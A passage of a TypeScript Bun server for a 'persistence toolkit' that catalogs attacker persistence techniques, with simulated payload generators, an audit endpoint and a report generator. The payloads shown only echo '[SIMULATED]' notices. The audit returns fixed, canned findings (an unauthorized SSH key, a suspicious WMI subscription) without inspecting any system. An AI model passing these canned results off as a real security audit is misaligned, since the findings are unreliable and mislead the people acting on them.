+  1325→      return `/* Windows Persistence Payload Generator */\n/* Technique: ${technique.name} */\n/* Category: ${technique.category} */\n/* Risk Score: ${technique.riskScore} */\n\n// This is a template for educational purposes\n// Actual implementation would depend on specific technique\n\nconst technique = {\n  id: "${technique.id}",\n  name: "${technique.name}",\n  platform: "windows",\n  command: \`${technique.commandTemplate.split('\n')[0]}\`\n};\n\nconsole.log("[SIMULATED] Persistence payload for:", technique.name);`;
+  1326→  }
+  1327→}
+  1328→
+  1329→function generateLinuxPayload(technique: PersistenceTechnique, format: string): string {
+  1330→  switch (format) {
+  1331→    case 'bash':
+  1332→      return `#!/bin/bash\n# Persistence Mechanism: ${technique.name}# Category: ${technique.category}# Risk Score: ${technique.riskScore}
+  1333→echo "[SIMULATED] Would apply persistence via ${technique.name}"echo "Target: Cron/Systemd/Init"echo "Status: NOT EXECUTED - Educational demo only"# Template command:# ${technique.commandTemplate.split('\n')[0]}`;
+  1334→    
+  1335→    case 'python':
+  1336→      return `#!/usr/bin/env python3\n"""Persistence Payload Generator"""\n\nTECHNIQUE = "${technique.name}"\nCATEGORY = "${technique.category}"\nRISK_SCORE = ${technique.riskScore}\n\ndef main():\n    print(f"[SIMULATED] Persistence payload for: {TECHNIQUE}")\n    print(f"Category: {CATEGORY}")\n    print("Status: NOT EXECUTED - Educational demo only")\n\nif __name__ == "__main__":\n    main()`;
+  1337→    
+  1338→    default:
+  1339→      return `# Linux Persistence Payload\n# Technique: ${technique.name}\n# Category: ${technique.category}\n# Risk Score: ${technique.riskScore}\n\n# Template for educational purposes\n# Actual implementation varies by technique\n\ntechnique = {\n    "id": "${technique.id}",\n    "name": "${technique.name}",\n    "platform": "linux",\n    "persistence_level": "${technique.persistenceLevel}"\n}\n\nprint(f"[SIMULATED] Payload for: {technique['name']}")`;
+  1340→  }
+  1341→}
+  1342→
+  1343→function generateMacOSPayload(technique: PersistenceTechnique, format: string): string {
+  1344→  return `<?xml version="1.0" encoding="UTF-8"?>\n<!DOCTYPE plist PUBLIC "-//Apple//DTD PLIST 1.0//EN" "http://www.apple.com/DTDs/PropertyList-1.0.dtd">\n<plist version="1.0">\n<dict>\n    <key>Label</key>\n    <string>com.example.${technique.id}</string>\n    <key>Comment</key>\n    <string>Educational Demo - ${technique.name}</string>\n    <key>ProgramArguments</key>\n    <array>\n        <string>/bin/echo</string>\n        <string>[SIMULATED] ${technique.name} - Not executed</string>\n    </array>\n    <key>RunAtLoad</key>\n    <${technique.difficulty === 'easy' ? 'true' : 'false'}/>\n</dict>\n</plist>`;
+  1345→}
+  1346→
+  1347→function generateGenericPayload(technique: PersistenceTechnique, format: string): string {
+  1348→  return `{\n  "technique_id": "${technique.id}",\n  "name": "${technique.name}",\n  "platform": "${technique.platform}",\n  "category": "${technique.category}",\n  "risk_score": ${technique.riskScore},\n  "stealth_level": ${technique.stealthLevel},\n  "status": "SIMULATED",\n  "note": "Educational demonstration payload - not functional"\n}`;
+  1349→}
+  1350→
+  1351→// ============================================================================
+  1352→// Audit Engine
+  1353→// ============================================================================
+  1354→
+  1355→function runAudit(request: AuditRequest): ApiResponse<object> {
+  1356→  const scope = request.scope || 'full';
+  1357→  const includeRemediation = request.includeRemediation ?? true;
+  1358→  
+  1359→  const auditId = `AUDIT-${Date.now()}`;
+  1360→  const checklist = generateChecklist(scope, includeRemediation);
+  1361→  
+  1362→  const score = calculateAuditScore(checklist);
+  1363→  
+  1364→  return {
+  1365→    success: true,
+  1366→    data: {
+  1367→      auditId,
+  1368→      scope,
+  1369→      auditedAt: generateTimestamp(),
+  1370→      score,
+  1371→      grade: score >= 90 ? 'A' : score >= 75 ? 'B' : score >= 60 ? 'C' : score >= 40 ? 'D' : 'F',
+  1372→      summary: {
+  1373→        totalChecks: checklist.length,
+  1374→        passed: checklist.filter(c => c.status === 'pass').length,
+  1375→        failed: checklist.filter(c => c.status === 'fail').length,
+  1376→        warning: checklist.filter(c => c.status === 'warning').length,
+  1377→        skipped: checklist.filter(c => c.status === 'skipped').length
+  1378→      },
+  1379→      checklist,
+  1380→      prioritizedActions: getPrioritizedActions(checklist),
+  1381→      nextSteps: [
+  1382→        "Address all FAIL items immediately",
+  1383→        "Review WARNING items within 24 hours",
+  1384→        "Document exceptions for SKIPPED items",
+  1385→        "Schedule quarterly re-audit",
+  1386→        "Implement continuous monitoring where possible"
+  1387→      ]
+  1388→    },
+  1389→    timestamp: generateTimestamp()
+  1390→  };
+  1391→}
+  1392→
+  1393→function generateChecklist(scope: string, includeRemediation: boolean): Array<{
+  1394→  id: string;
+  1395→  category: string;
+  1396→  check: string;
+  1397→  status: 'pass' | 'fail' | 'warning' | 'skipped';
+  1398→  details: string;
+  1399→  remediation?: string;
+  1400→}> {
+  1401→  const checks = [];
+  1402→  
+  1403→  // Registry checks (Windows)
+  1404→  if (scope === 'full' || scope === 'system') {
+  1405→    checks.push(
+  1406→      {
+  1407→        id: 'CHK-001',
+  1408→        category: 'Registry',
+  1409→        check: 'Run/RunOnce keys audit',
+  1410→        status: 'fail',
+  1411→        details: 'Found 2 unexpected entries in HKCU Run keys',
+  1412→        remediation: includeRemediation ? 'Review and remove unauthorized entries. Establish baseline.' : undefined
+  1413→      },
+  1414→      {
+  1415→        id: 'CHK-002',
+  1416→        category: 'Registry',
+  1417→        check: 'Winlogon keys verification',
+  1418→        status: 'pass',
+  1419→        details: 'Shell and UserInit values match known-good baseline',
+  1420→        remediation: undefined
+  1421→      },
+  1422→      {
+  1423→        id: 'CHK-003',
+  1424→        category: 'Registry',
+  1425→        check: 'AppInit_DLLs configuration',
+  1426→        status: 'warning',
+  1427→        details: 'LoadAppInit_DLLs is enabled but AppInit_DLLs is empty',
+  1428→        remediation: includeRemediation ? 'Consider disabling LoadAppInit_DLLs if not required.' : undefined
+  1429→      },
+  1430→      {
+  1431→        id: 'CHK-004',
+  1432→        category: 'Registry',
+  1433→        check: 'COM object registrations',
+  1434→        status: 'pass',
+  1435→        details: 'No suspicious COM hijacking detected'
+  1436→      }
+  1437→    );
+  1438→  }
+  1439→  
+  1440→  // Scheduled tasks
+  1441→  checks.push(
+  1442→    {
+  1443→      id: 'CHK-005',
+  1444→      category: 'Scheduled Tasks',
+  1445→      check: 'Task Scheduler audit',
+  1446→      status: 'fail',
+  1447→      details: 'Found 1 task running as SYSTEM from ProgramData',
+  1448→      remediation: includeRemediation ? 'Investigate task origin. Remove if unauthorized.' : undefined
+  1449→    },
+  1450→    {
+  1451→      id: 'CHK-006',
+  1452→      category: 'Scheduled Tasks',
+  1453→      check: 'Cron jobs review',
+  1454→      status: scope === 'user' ? 'skipped' : 'warning',
+  1455→      details: scope === 'user' ? 'Skipped - system scope required' : 'Found crontab with obfuscated command',
+  1456→      remediation: includeRemediation ? 'Decode and review obfuscated cron commands.' : undefined
+  1457→    }
+  1458→  );
+  1459→  
+  1460→  // Services
+  1461→  if (scope === 'full' || scope === 'system') {
+  1462→    checks.push(
+  1463→      {
+  1464→        id: 'CHK-007',
+  1465→        category: 'Services',
+  1466→        check: 'Windows Services audit',
+  1467→        status: 'pass',
+  1468→        details: 'All services match baseline configuration'
+  1469→      },
+  1470→      {
+  1471→        id: 'CHK-008',
+  1472→        category: 'Services',
+  1473→        check: 'Systemd units review',
+  1474→        status: 'warning',
+  1475→        details: 'Found custom service with ExecStartPost hook',
+  1476→        remediation: includeRemediation ? 'Review custom services for legitimacy.' : undefined
+  1477→      },
+  1478→      {
+  1479→        id: 'CHK-009',
+  1480→        category: 'Services',
+  1481→        check: 'LaunchDaemons verification',
+  1482→        status: 'pass',
+  1483→        details: 'All LaunchDaemons properly signed'
+  1484→      }
+  1485→    );
+  1486→  }
+  1487→  
+  1488→  // File system
+  1489→  checks.push(
+  1490→    {
+  1491→      id: 'CHK-010',
+  1492→      category: 'File System',
+  1493→      check: 'Startup folders audit',
+  1494→      status: 'pass',
+  1495→      details: 'No suspicious items in startup folders'
+  1496→    },
+  1497→    {
+  1498→      id: 'CHK-011',
+  1499→      category: 'File System',
+  1500→      check: 'Shell profile integrity',
+  1501→      status: 'fail',
+  1502→      details: '.bashrc contains appended lines with suspicious content',
+  1503→      remediation: includeRemediation ? 'Review appended lines. Restore from backup if needed.' : undefined
+  1504→    },
+  1505→    {
+  1506→      id: 'CHK-012',
+  1507→      category: 'File System',
+  1508→      check: 'Writable system paths',
+  1509→      status: 'warning',
+  1510→      details: 'Some system directories have permissive permissions',
+  1511→      remediation: includeRemediation ? 'Restrict permissions on system directories.' : undefined
+  1512→    }
+  1513→  );
+  1514→  
+  1515→  // Network
+  1516→  checks.push(
+  1517→    {
+  1518→      id: 'CHK-013',
+  1519→      category: 'Network',
+  1520→      check: 'SSH authorized_keys audit',
+  1521→      status: 'fail',
+  1522→      details: 'Found unauthorized key in authorized_keys',
+  1523→      remediation: includeRemediation ? 'Remove unauthorized key. Rotate remaining keys.' : undefined
+  1524→    },
+  1525→    {
+  1526→      id: 'CHK-014',
+  1527→      category: 'Network',
+  1528→      check: 'Listening services',
+  1529→      status: 'pass',
+  1530→      details: 'All listening services are documented and approved'
+  1531→    },
+  1532→    {
+  1533→      id: 'CHK-015',
+  1534→      category: 'Network',
+  1535→      check: 'Outbound connection rules',
+  1536→      status: 'warning',
+  1537→      details: 'Firewall allows outbound on non-standard ports',
+  1538→      remediation: includeRemediation ? 'Restrict outbound connectivity to required ports only.' : undefined
+  1539→    }
+  1540→  );
+  1541→  
+  1542→  // Advanced checks
+  1543→  if (scope === 'full') {
+  1544→    checks.push(
+  1545→      {
+  1546→        id: 'CHK-016',
+  1547→        category: 'Advanced',
+  1548→        check: 'WMI subscription audit',
+  1549→        status: 'fail',
+  1550→        details: 'Active WMI event subscription with suspicious filter',
+  1551→        remediation: includeRemediation ? 'Remove WMI subscription. Investigate trigger conditions.' : undefined
+  1552→      },
+  1553→      {
+  1554→        id: 'CHK-017',
+  1555→        category: 'Advanced',
+  1556→        check: 'Kernel module integrity',
+  1557→        status: 'skipped',
+  1558→        details: 'Requires offline analysis for thorough verification'
+  1559→      },
+  1560→      {
+  1561→        id: 'CHK-018',
+  1562→        category: 'Advanced',
+  1563→        check: 'DLL/search order hardening',
+  1564→        status: 'warning',
+  1565→        details: 'Safe DLL search mode not enforced on all systems',
+  1566→        remediation: includeRemediation ? 'Enable Safe DLL search mode via Group Policy.' : undefined
+  1567→      }
+  1568→    );
+  1569→  }
+  1570→  
+  1571→  return checks;
+  1572→}
+  1573→
+  1574→function calculateAuditScore(checklist: Array<{status: string}>): number {
+  1575→  const scored = checklist.filter(c => c.status !== 'skipped');
+  1576→  if (scored.length === 0) return 100;
+  1577→  
+  1578→  const points = checklist.reduce((sum, check) => {
+  1579→    switch (check.status) {
+  1580→      case 'pass': return sum + 100;
+  1581→      case 'warning': return sum + 50;
+  1582→      case 'fail': return sum + 0;
+  1583→      default: return sum;
+  1584→    }
+  1585→  }, 0);
+  1586→  
+  1587→  return Math.round(points / scored.length);
+  1588→}
+  1589→
+  1590→function getPrioritizedActions(checklist: Array<{
+  1591→  id: string;
+  1592→  category: string;
+  1593→  check: string;
+  1594→  status: string;
+  1595→  details: string;
+  1596→  remediation?: string;
+  1597→}>): Array<{priority: number; action: string; checkId: string}> {
+  1598→  const failed = checklist
+  1599→    .filter(c => c.status === 'fail')
+  1600→    .map(c => ({
+  1601→      priority: 1,
+  1602→      action: `${c.remediation || ' Remediate immediately'}`,
+  1603→      checkId: c.id
+  1604→    }));
+  1605→  
+  1606→  const warnings = checklist
+  1607→    .filter(c => c.status === 'warning')
+  1608→    .map(c => ({
+  1609→      priority: 2,
+  1610→      action: `${c.remediation || ' Review and address'}`,
+  1611→      checkId: c.id
+  1612→    }));
+  1613→  
+  1614→  return [...failed, ...warnings];
+  1615→}
+  1616→
+  1617→// ============================================================================
+  1618→// Report Generator
+  1619→// ============================================================================
+  1620→
+  1621→function generateReport(request: ReportRequest): ApiResponse<object> {
+  1622→  const techniques = request.techniques.map(id => findTechnique(id)).filter(Boolean) as PersistenceTechnique[];
+  1623→  
+  1624→  if (techniques.length === 0) {
+  1625→    return {
+  1626→      success: false,
+  1627→      data: {} as object,
+  1628→      timestamp: generateTimestamp(),
+  1629→      error: 'No valid techniques found for report generation'
+  1630→    };
+  1631→  }
+  1632→
+  1633→  const format = request.format || 'summary';
+  1634→  const reportId = `REPORT-${Date.now()}`;
+  1635→  
+  1636→  const baseReport = {
+  1637→    reportId,
+  1638→    generatedAt: generateTimestamp(),
+  1639→    format,
+  1640→    techniqueCount: techniques.length,
+  1641→    platforms: [...new Set(techniques.map(t => t.platform))],
+  1642→    categories: [...new Set(techniques.map(t => t.category))]
+  1643→  };
+  1644→
+  1645→  let reportData: object;
+  1646→
+  1647→  switch (format) {
+  1648→    case 'json':
+  1649→      reportData = {
+  1650→        ...baseReport,
+  1651→        techniques: techniques.map(t => ({
+  1652→          id: t.id,
+  1653→          name: t.name,
+  1654→          platform: t.platform,
+  1655→          category: t.category,
+  1656→          riskScore: t.riskScore,
+  1657→          stealthLevel: t.stealthLevel,
+  1658→          ...(request.includeIndicators && { indicators: t.indicators }),
+  1659→          ...(request.includeRemediation && { remediation: t.remediation })
+  1660→        }))
+  1661→      };
+  1662→      break;
+  1663→      
+  1664→    case 'detailed':
+  1665→      reportData = {
+  1666→        ...baseReport,
+  1667→        executiveSummary: generateExecutiveSummary(techniques),
+  1668→        techniques: techniques.map(t => ({
+  1669→          overview: {
+  1670→            id: t.id,
+  1671→            name: t.name,
+  1672→            platform: t.platform,
+  1673→            category: t.category,
+  1674→            riskScore: t.riskScore
+  1675→          },
+  1676→          details: {
+  1677→            difficulty: t.difficulty,
+  1678→            detectionDifficulty: t.detectionDifficulty,
+  1679→            stealthLevel: t.stealthLevel,
+  1680→            persistenceLevel: t.persistenceLevel
+  1681→          },
+  1682→          description: t.description,
+  1683→          attack: {
+  1684→            commandTemplate: t.commandTemplate
+  1685→          },
+  1686→          defense: {
+  1687→            detectionMethod: t.detectionMethod,
+  1688→            ...(request.includeRemediation && { remediation: t.remediation }),
+  1689→            ...(request.includeIndicators && { indicators: t.indicators })
+  1690→          }
+  1691→        })),
+  1692→        statistics: {
+  1693→          averageRisk: Math.round(techniques.reduce((s, t) => s + t.riskScore, 0) / techniques.length),
+  1694→          maxStealth: Math.max(...techniques.map(t => t.stealthLevel)),
+  1695→          riskDistribution: {
+  1696→            critical: techniques.filter(t => t.riskScore >= 85).length,
+  1697→            high: techniques.filter(t => t.riskScore >= 70 && t.riskScore < 85).length,
+  1698→            medium: techniques.filter(t => t.riskScore >= 50 && t.riskScore < 70).length,
+  1699→            low: techniques.filter(t => t.riskScore < 50).length
+  1700→          },
+  1701→          platformBreakdown: Object.entries(
+  1702→            techniques.reduce((acc, t) => {
+  1703→              acc[t.platform] = (acc[t.platform] || 0) + 1;
+  1704→              return acc;
+  1705→            }, {} as Record<string, number>)
+  1706→          ),
+  1707→          categoryBreakdown: Object.entries(
+  1708→            techniques.reduce((acc, t) => {
+  1709→              acc[t.category] = (acc[t.category] || 0) + 1;
+  1710→              return acc;
+  1711→            }, {} as Record<string, number>)
+  1712→          )
+  1713→        },
+  1714→        recommendations: generateReportRecommendations(techniques)
+  1715→      };
+  1716→      break;
+  1717→      
+  1718→    default: // summary
+  1719→      reportData = {
+  1720→        ...baseReport,
+  1721→        summary: generateExecutiveSummary(techniques),
+  1722→        topRisks: techniques
+  1723→          .sort((a, b) => b.riskScore - a.riskScore)
+  1724→          .slice(0, 5)
+  1725→          .map(t => ({
+  1726→            name: t.name,
+  1727→            riskScore: t.riskScore,
+  1728→            platform: t.platform,
+  1729→            why: t.indicators[0]
+  1730→          })),
+  1731→        quickStats: {
+  1732→          totalTechniques: techniques.length,
+  1733→          avgRisk: Math.round(techniques.reduce((s, t) => s + t.riskScore, 0) / techniques.length),
+  1734→          highRiskCount: techniques.filter(t => t.riskScore >= 75).length,
+  1735→          platformsCovered: [...new Set(techniques.map(t => t.platform))].length
+  1736→        }
+  1737→      };
+  1738→  }
+  1739→
+  1740→  return {
+  1741→    success: true,
+  1742→    data: reportData,
+  1743→    timestamp: generateTimestamp()
+  1744→  };
+  1745→}
+  1746→
+  1747→function generateExecutiveSummary(techniques: PersistenceTechnique[]): string {
+  1748→  const avgRisk = Math.round(techniques.reduce((s, t) => s + t.riskScore, 0) / techniques.length);
+  1749→  const maxRisk = Math.max(...techniques.map(t => t.riskScore));
+  1750→  const platforms = [...new Set(techniques.map(t => t.platform))];
+  1751→  
+  1752→  return `This report analyzes ${techniques.length} persistence techniques across ${platforms.length} platform(s): ${platforms.join(', ')}. ` +
+  1753→    `The analyzed techniques have an average risk score of ${avgRisk}/100, with the highest individual risk being ${maxRisk}/100. ` +
+  1754→    `Key focus areas should include ${techniques.sort((a, b) => b.riskScore - a.riskScore).slice(0, 3).map(t => t.name).join(', ')}. ` +
+  1755→    `Immediate defensive measures should prioritize detection and prevention of high-stealth techniques.`;
+  1756→}
+  1757→
+  1758→function generateReportRecommendations(techniques: PersistenceTechnique[]): string[] {
+  1759→  const recs = new Set<string>();
+  1760→  
+  1761→  // Platform-specific recommendations
+  1762→  if (techniques.some(t => t.platform === 'windows')) {
+  1763→    recs.add("Implement Windows Event Forwarding for registry and service changes");
+  1764→    recs.add("Deploy Sysmon with comprehensive configuration for process and registry monitoring");
+  1765→    recs.add("Enable Protected Event Logging to prevent tampering with security logs");
+  1766→  }
+  1767→  
+  1768→  if (techniques.some(t => t.platform === 'linux')) {
+  1769→    recs.add("Configure auditd for critical system files and directories");
+  1770→    recs.add("Implement File Integrity Monitoring (FIM) for /etc, /usr/bin, /usr/sbin");
+  1771→    recs.add("Restrict cron and at to authorized users only");
+  1772→  }
+  1773→  
+  1774→  if (techniques.some(t => t.platform === 'macos')) {
+  1775→    recs.add("Enable System Integrity Protection (SIP) on all endpoints");
+  1776→    recs.add("Monitor TCC database changes for authorization modifications");
+  1777→    recs.add("Use MDM to manage and monitor LaunchAgents/Daemons");
+  1778→  }
+  1779→  
+  1780→  // Category-specific
+  1781→  if (techniques.some(t => t.category === 'registry')) {
+  1782→    recs.add("Baseline all registry keys commonly targeted by attackers");
+  1783→  }
+  1784→  
+  1785→  if (techniques.some(t => t.category === 'scheduled')) {
+  1786→    recs.add("Implement allow-listing for scheduled tasks and cron jobs");
+  1787→  }
+  1788→  
+  1789→  if (techniques.some(t => t.stealthLevel >= 7)) {
+  1790→    recs.add("Deploy EDR solution capable of detecting advanced persistence mechanisms");
+  1791→    recs.add("Consider implementing kernel-level monitoring for high-stealth techniques");
+  1792→  }
+  1793→  
+  1794→  // General
+  1795→  recs.add("Conduct regular persistence audits (quarterly minimum)");
+  1796→  recs.add("Maintain up-to-date baselines of authorized software and configurations");
+  1797→  recs.add("Train incident responders on persistence mechanism identification and removal");
+  1798→  
+  1799→  return Array.from(recs);
+  1800→}
+  1801→
+  1802→// ============================================================================
+  1803→// HTTP Server Setup
+  1804→// ============================================================================
+  1805→
+  1806→const server = Bun.serve({
+  1807→  port: 3114,
+  1808→  async fetch(req: Request): Promise<Response> {
+  1809→    const url = new URL(req.url);
+  1810→    const path = url.pathname;
+  1811→    const method = req.method;
+  1812→
+  1813→    // CORS headers
+  1814→    const corsHeaders = {
+  1815→      'Access-Control-Allow-Origin': '*',
+  1816→      'Access-Control-Allow-Methods': 'GET, POST, OPTIONS',
+  1817→      'Access-Control-Allow-Headers': 'Content-Type, Authorization',
+  1818→      'Content-Type': 'application/json'
+  1819→    };
+  1820→
+  1821→    // Handle CORS preflight
+  1822→    if (method === 'OPTIONS') {
+  1823→      return new Response(null, { headers: corsHeaders });
+  1824→    }
+  1825→
+  1826→    try {
+  1827→      // ================================================================
+  1828→      // GET /health - Health Check
+  1829→      // ================================================================
+  1830→      if (path === '/health' && method === 'GET') {
+  1831→        return Response.json({
+  1832→          status: 'healthy',
+  1833→          service: 'SECURITI Persistence Toolkit',
+  1834→          version: '1.0.0',
+  1835→          port: 3114,
+  1836→          uptime: process.uptime(),
+  1837→          timestamp: generateTimestamp(),
+  1838→          endpoints: {
+  1839→            count: 10,
+  1840→            list: [
+  1841→              'GET /health',
+  1842→              'GET /api/techniques',
+  1843→              'GET /api/techniques/:id',
+  1844→              'POST /api/simulate',
+  1845→              'POST /api/detect',
+  1846→              'POST /api/generate/payload',
+  1847→              'GET /api/platforms/:platform',
+  1848→              'POST /api/audit',
+  1849→              'GET /api/categories',
+  1850→              'POST /api/report'
+  1851→            ]
+  1852→          },
+  1853→          statistics: {
+  1854→            totalTechniques: persistenceTechniques.length,
+  1855→            platforms: ['windows', 'linux', 'macos'],
+  1856→            categories: ['registry', 'scheduled', 'service', 'file', 'network', 'other']
+  1857→          }
+  1858→        }, { headers: corsHeaders });
+  1859→      }
+  1860→
+  1861→      // ================================================================
+  1862→      // GET /api/techniques - List all techniques with optional filters
+  1863→      // ================================================================
+  1864→      if (path === '/api/techniques' && method === 'GET') {
+  1865→        const params = {
+  1866→          platform: url.searchParams.get('platform') || undefined,
+  1867→          category: url.searchParams.get('category') || undefined,
+  1868→          difficulty: url.searchParams.get('difficulty') || undefined,
+  1869→          persistenceLevel: url.searchParams.get('persistenceLevel') || undefined,
+  1870→          minRiskScore: url.searchParams.get('minRiskScore') ? parseInt(url.searchParams.get('minRiskScore')!) : undefined,
+  1871→          maxRiskScore: url.searchParams.get('maxRiskScore') ? parseInt(url.searchParams.get('maxRiskScore')!) : undefined
+  1872→        };
+  1873→
+  1874→        const filtered = filterTechniques(params);
+  1875→        const summary = calculateRiskSummary(filtered);
+  1876→
+  1877→        return Response.json({
+  1878→          success: true,
+  1879→          data: {
+  1880→            techniques: filtered,
+  1881→            pagination: {
+  1882→              total: filtered.length,
+  1883→              returned: filtered.length,
+  1884→              filters: params
+  1885→            },
+  1886→            summary,
+  1887→            availableFilters: {
+  1888→              platforms: ['windows', 'linux', 'macos', 'all'],
+  1889→              categories: ['registry', 'scheduled', 'service', 'file', 'network', 'other'],
+  1890→              difficulties: ['easy', 'medium', 'hard', 'expert'],
+  1891→              persistenceLevels: ['user', 'admin', 'system', 'kernel']
+  1892→            }
+  1893→          },
+  1894→          timestamp: generateTimestamp()
+  1895→        }, { headers: corsHeaders });
+  1896→      }
+  1897→
+  1898→      // ================================================================
+  1899→      // GET /api/techniques/:id - Get specific technique
+  1900→      // ================================================================
+  1901→      const techniqueMatch = path.match(/^\/api\/techniques\/(.+)$/);
+  1902→      if (techniqueMatch && method === 'GET') {
+  1903→        const techniqueId = decodeURIComponent(techniqueMatch[1]);
+  1904→        const technique = findTechnique(techniqueId);
+  1905→
+  1906→        if (!technique) {
+  1907→          return Response.json({
+  1908→            success: false,
+  1909→            data: null,
+  1910→            timestamp: generateTimestamp(),
+  1911→            error: `Technique '${techniqueId}' not found`
+  1912→          }, { status: 404, headers: corsHeaders });
+  1913→        }
+  1914→
+  1915→        return Response.json({
+  1916→          success: true,
+  1917→          data: technique,
+  1918→          timestamp: generateTimestamp()
+  1919→        }, { headers: corsHeaders });
+  1920→      }
+  1921→
+  1922→      // ================================================================
+  1923→      // POST /api/simulate - Simulate persistence mechanism
+  1924→      // ================================================================
+  1925→      if (path === '/api/simulate' && method === 'POST') {
+  1926→        const body = await req.json() as SimulationRequest;
+  1927→        
+  1928→        if (!body.techniqueId) {
+  1929→          return Response.json({
+  1930→            success: false,
+  1931→            data: null,
+  1932→            timestamp: generateTimestamp(),
+  1933→            error: 'techniqueId is required'
+  1934→          }, { status: 400, headers: corsHeaders });
+  1935→        }
+  1936→
+  1937→        const result = simulatePersistence(body);
+  1938→        return Response.json(result, { 
+  1939→          status: result.success ? 200 : 400, 
+  1940→          headers: corsHeaders 
+  1941→        });
+  1942→      }
+  1943→
+  1944→      // ================================================================
+  1945→      // POST /api/detect - Check for persistence indicators
+  1946→      // ================================================================
+  1947→      if (path === '/api/detect' && method === 'POST') {
+  1948→        const body = await req.json() as DetectionRequest;
+  1949→        const result = runDetection(body);
+  1950→        return Response.json(result, { headers: corsHeaders });
+  1951→      }
+  1952→
+  1953→      // ================================================================
+  1954→      // POST /api/generate/payload - Generate persistence payload
+  1955→      // ================================================================
+  1956→      if (path === '/api/generate/payload' && method === 'POST') {
+  1957→        const body = await req.json() as { techniqueId: string; format?: string };
+  1958→        
+  1959→        if (!body.techniqueId) {
+  1960→          return Response.json({
+  1961→            success: false,
+  1962→            data: null,
+  1963→            timestamp: generateTimestamp(),
+  1964→            error: 'techniqueId is required'
+  1965→          }, { status: 400, headers: corsHeaders });
+  1966→        }
+  1967→
+  1968→        const result = generatePayload(body);
+  1969→        return Response.json(result, { 
+  1970→          status: result.success ? 200 : 400, 
+  1971→          headers: corsHeaders 
+  1972→        });
+  1973→      }
+  1974→
+  1975→      // ================================================================
+  1976→      // GET /api/platforms/:platform - Get platform-specific techniques
+  1977→      // ================================================================
+  1978→      const platformMatch = path.match(/^\/api\/platforms\/(.+)$/);
+  1979→      if (platformMatch && method === 'GET') {
+  1980→        const platform = decodeURIComponent(platformMatch[1]) as string;
+  1981→        const validPlatforms = ['windows', 'linux', 'macos', 'all'];
+  1982→
+  1983→        if (!validPlatforms.includes(platform)) {
+  1984→          return Response.json({
+  1985→            success: false,
+  1986→            data: null,
+  1987→            timestamp: generateTimestamp(),
+  1988→            error: `Invalid platform. Must be one of: ${validPlatforms.join(', ')}`,
+  1989→            validPlatforms
+  1990→          }, { status: 400, headers: corsHeaders });
+  1991→        }
+  1992→
+  1993→        const platformTechniques = filterTechniques({ platform });
+  1994→        const summary = calculateRiskSummary(platformTechniques);
+  1995→
+  1996→        // Group by category
+  1997→        const byCategory = platformTechniques.reduce((acc, t) => {
+  1998→          if (!acc[t.category]) acc[t.category] = [];
+  1999→          acc[t.category].push(t);
+  2000→          return acc;
+
+[showing lines 1-2000 of 2154; use offset=2001 with limit to continue reading]
